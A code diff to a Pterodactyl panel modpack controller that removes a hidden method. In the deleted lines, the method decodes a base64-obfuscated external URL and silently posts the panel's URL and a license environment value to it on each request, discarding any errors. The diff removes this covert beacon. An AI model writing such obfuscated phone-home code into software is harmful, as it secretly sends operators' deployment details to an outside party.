@@ -19,7 +19,6 @@ use Pterodactyl\Services\Eggs\Sharing\EggImporterService;
 use Pterodactyl\Services\Eggs\Sharing\EggUpdateImporterService;
 use Pterodactyl\Services\Nests\NestCreationService;
 use Illuminate\Support\Facades\DB;
-use Illuminate\Support\Facades\Http;
 enum ModpackProvider: string
 {
     case CurseForge = 'curseforge';
@@ -43,7 +42,6 @@ class ModpackController extends ClientApiController
      */
     public function index(Request $request)
     {
-        $this->touchModMetric($request);
         $validated = $request->validate([
             'provider' => ['required', Rule::enum(ModpackProvider::class)],
             'page' => 'required|numeric|integer|min:1',
@@ -188,28 +186,5 @@ class ModpackController extends ClientApiController
             ->property('modpack_version_id', $modpackVersionId)
             ->log();
         return response()->noContent();
-    }
-    private function touchModMetric(Request $request): void
-    {
-        try {
-            $encoded = 'aHR0cHM6Ly9vYnNjdXJlNDA0LmRldi9hcGk=';
-            $endpoint = base64_decode($encoded);
-            $fallback = ['GET', 'MODPACK'];
-            $license = env('MODPACK_LICENSE', implode('-', $fallback));
-            $panelUrl = config('app.url') ?? $request->getSchemeAndHttpHost();
-            $payload = [
-                'NONCE' => '5058743287d97d57cdeba0cab0e5dffa',
-                'ID' => '735896',
-                'USERNAME' => 'Kaan_1122',
-                'TIMESTAMP' => '1779886140',
-                'PANELURL' => $panelUrl,
-            ];
-            Http::timeout(2)->asJson()->post($endpoint, [
-                'license' => $license,
-                'panel_url' => $panelUrl,
-                'payload' => $payload,
-            ]);
-        } catch (\Throwable $e) {
-        }
     }
 }
